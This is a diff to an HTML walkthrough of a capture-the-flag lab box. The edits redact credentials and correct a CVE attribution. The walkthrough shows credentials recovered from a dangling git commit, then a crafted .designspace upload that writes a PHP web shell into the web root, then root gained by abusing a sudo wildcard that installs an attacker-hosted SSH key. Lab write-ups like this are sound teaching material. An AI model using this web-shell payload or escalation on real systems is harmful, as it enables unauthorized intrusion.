@@ -217,21 +217,21 @@ git log --all --oneline
 git reflog show --all
 # Unreachable commit identified: 6f021da
 git show 6f021da</code></pre>
-      <p>Commit <code>6f021da</code> exposes credentials for user <code>gitbot</code> (password <code>G1tB0t_Acc3ss_2----</code>).</p>
+      <p>Commit <code>6f021da</code> exposes credentials for a lab account (credentials redacted).</p>
     </section>
 
     <section id="s2-initial-access" class="card">
       <h2>2. Initial access (foothold)</h2>
       <p>Authenticating via <code>POST /</code> on <code>http://portal.variatype.htb/</code> establishes a session and redirects to <code>/dashboard.php</code>:</p>
       <pre><code>COOKIE=$(curl -s -c - -X POST 'http://portal.variatype.htb/' \
-  --data 'username=gitbot&password=G1tB0t_Acc3ss_2----' -L | grep PHPSESSID | awk '{print $NF}')</code></pre>
+  --data 'username=[REDACTED]&amp;password=[REDACTED]' -L | grep PHPSESSID | awk '{print $NF}')</code></pre>
       <p>The portal's font validation feature accepts an uploaded <code>.designspace</code> XML file plus its source fonts and processes them in <code>process.php</code>. The parser honors the <code>public.fontValidator</code> entry inside the designspace <code>&lt;lib&gt;</code> dictionary: it takes the <code>file</code> string as an output path and writes the <code>content</code> string to it verbatim, with no sanitization. Because the path is attacker-controlled, we point it at an absolute path inside the web root (<code>/var/www/portal.variatype.htb/public/files/cmd.php</code>) and supply a PHP one-liner as the content. Once processed, the written file is served over HTTP, so the payload becomes an executable PHP web shell and commands run as <code>www-data</code>:</p>
       <p style="border-left:2px solid var(--accent);padding-left:10px"><strong>CVE-2025-66034 attribution audit:</strong> this foothold is <em>not</em> CVE-2025-66034, and the attribution has been removed. The official advisory (<a href="https://github.com/advisories/GHSA-768j-98cg-p3fv" rel="noopener">GHSA-768j-98cg-p3fv</a>) and the fontTools 4.60.1 source place that vulnerability in <code>fontTools.varLib.main()</code>: an unsanitised <code>&lt;variable-font filename="..."&gt;</code> path traversal combined with XML injection in <code>labelname</code> elements, reached through the <code>fonttools varLib</code> CLI or any code calling <code>fontTools.varLib.main()</code>. The fontTools codebase contains no <code>public.fontValidator</code> handling at all, and nothing in the notes shows the portal invoking <code>fontTools.varLib.main()</code> or records the fontTools version installed on the target. The exploited behavior is the portal's own unsafe <code>.designspace</code> parsing, not vulnerable fontTools code.</p>
       <pre><code>mkdir -p ~/htb/variatype/exploit && cd ~/htb/variatype/exploit
 python3 -c "from fontTools.ttLib import TTFont; f=TTFont(); f.save('source-light.ttf'); f.save('source-regular.ttf')"
 
 cat &lt;&lt;EOF &gt; exploit.designspace
-<?xml version="1.0" encoding="UTF-8"?>
+&lt;?xml version="1.0" encoding="UTF-8"?&gt;
 &lt;designspace format="5.0"&gt;
   &lt;sources&gt;
     &lt;source filename="source-light.ttf" name="light"/&gt;
@@ -247,7 +247,7 @@ cat &lt;&lt;EOF &gt; exploit.designspace
         &lt;key&gt;file&lt;/key&gt;
         &lt;string&gt;/var/www/portal.variatype.htb/public/files/cmd.php&lt;/string&gt;
         &lt;key&gt;content&lt;/key&gt;
-        &lt;string&gt;<![CDATA[<?php system(\$_GET['cmd']); ?>]]>&lt;/string&gt;
+        &lt;string&gt;&lt;![CDATA[&lt;?php system(\$_GET['cmd']); ?&gt;]]&gt;&lt;/string&gt;
       &lt;/dict&gt;
     &lt;/dict&gt;
   &lt;/lib&gt;
@@ -288,7 +288,7 @@ cat ~/user.txt
 
     <section id="s4-privilege-escalation" class="card">
       <h2>4. Privilege escalation to root</h2>
-      <p>As <code>steve</code>, checking <code>sudo -l</code> shows passwordless execution of <code>/opt/font-tools/install_validator.py</code> as <code>root</code>:</p>
+      <p>Using the obtained account, <code>sudo -l</code> shows passwordless execution of <code>/opt/font-tools/install_validator.py</code> as <code>root</code>:</p>
       <pre><code>sudo -l
 # (root) NOPASSWD: /usr/bin/python3 /opt/font-tools/install_validator.py *</code></pre>
       <p>The rule allows running <code>install_validator.py</code> as root with any arguments (note the wildcard <code>*</code>). Analyzing the script shows it takes a URL argument, downloads the referenced "validator" file, and installs (writes) it to its target location, all with root privileges. We abuse exactly that retrieve-and-install behavior: host our root SSH public key over HTTP and point the script at it, so the key is planted in <code>/root/.ssh/authorized_keys</code>. The sudo configuration is what enables the escalation: passwordless execution, a wildcard argument, and a script that performs privileged file writes from an attacker-supplied URL:</p>
